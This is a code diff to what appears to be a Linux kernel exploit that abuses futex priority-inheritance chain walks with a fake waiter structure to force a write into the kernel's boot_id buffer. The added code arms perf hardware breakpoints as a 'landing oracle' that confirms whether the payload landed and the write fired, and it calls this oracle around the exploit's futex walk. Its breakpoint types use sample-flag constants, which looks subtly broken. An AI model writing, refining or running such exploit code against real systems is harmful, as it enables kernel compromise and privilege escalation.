@@ -49,6 +49,58 @@ int slide_paint_links(void) {
   return v;
 }
 
+/* perf hardware-breakpoint landing oracle: watchpoints on the fake W0's
+ * prio field (read by the walk's tree comparator) and on the boot_id
+ * buffer (write target). Fires are observable in userspace regardless
+ * of whether the walk later crashes — turning "did the payload land /
+ * did the write fire" from a crash-or-nothing guess into direct
+ * evidence. Requires perf_event_paranoid <= 1 (observed -1). */
+#include <linux/perf_event.h>
+#include <sys/syscall.h>
+#include <poll.h>
+
+static int slide_bp_watch(uintptr_t addr, uint64_t bp_type, unsigned len) {
+  struct perf_event_attr attr;
+  memset(&attr, 0, sizeof(attr));
+  attr.size = sizeof(attr);
+  attr.type = PERF_TYPE_BREAKPOINT;
+  attr.bp_type = bp_type;
+  attr.bp_addr = (uint64_t)addr;
+  attr.bp_len = len;
+  attr.disabled = 0;
+  attr.exclude_kernel = 0;
+  attr.exclude_hv = 1;
+  errno = 0;
+  int fd = (int)syscall(__NR_perf_event_open, &attr, 0, -1, -1, 0);
+  return fd;
+}
+
+static int slide_bp_count(int fd) {
+  if (fd < 0) return -1;
+  uint64_t count = 0;
+  ssize_t n = read(fd, &count, sizeof(count));
+  return (n == (ssize_t)sizeof(count)) ? (int)count : -1;
+}
+
+void slide_bp_report(const char *tag) {
+  static int w0_fd = -1, bootid_fd = -1;
+  static int armed = 0;
+  if (!armed) {
+    armed = 1;
+    if (!fake_w0) {
+      pr_warning("slide bp: no fake_w0 yet\n");
+      return;
+    }
+    w0_fd = slide_bp_watch(fake_w0 + FAKE_WAITER_PRIO_OFF, PERF_SAMPLE_READ, 4);
+    bootid_fd = slide_bp_watch(SLIDE_RANDOM_BOOT_ID_DATA, PERF_SAMPLE_WRITE, 8);
+    pr_info("slide bp armed: w0(%016zx) fd=%d bootid fd=%d\n",
+            (size_t)(fake_w0 + FAKE_WAITER_PRIO_OFF), w0_fd, bootid_fd);
+  }
+  pr_info("slide bp [%s]: w0_prio_reads=%d bootid_writes=%d\n", tag,
+          slide_bp_count(w0_fd), slide_bp_count(bootid_fd));
+  fflush(stdout); fflush(stderr); fsync(STDOUT_FILENO); fsync(STDERR_FILENO);
+}
+
 static uint32_t slide_f_wait;
 static uint32_t slide_f_pi_target;
 static uint32_t slide_f_pi_chain;
@@ -470,11 +522,13 @@ consume_fire:
     if (mode == 2 || mode == 3) {
       pr_info("slide consumer walk firing (futex LOCK_PI timed 30ms)\n");
       fflush(stdout); fflush(stderr); fsync(STDOUT_FILENO); fsync(STDERR_FILENO);
+      slide_bp_report("pre-walk");
       struct timespec ft = {.tv_sec = 0, .tv_nsec = 30 * 1000 * 1000};
       errno = 0;
       long fret = futex_op(&slide_f_pi_target, FUTEX_LOCK_PI, 0, &ft, NULL, 0);
       pr_info("slide consumer futex walk ret=%ld errno=%d\n", fret, errno);
       fflush(stdout); fflush(stderr); fsync(STDOUT_FILENO); fsync(STDERR_FILENO);
+      slide_bp_report("post-walk");
       if (fret == 0) {
         futex_op(&slide_f_pi_target, FUTEX_UNLOCK_PI, 0, NULL, NULL, 0);
       }
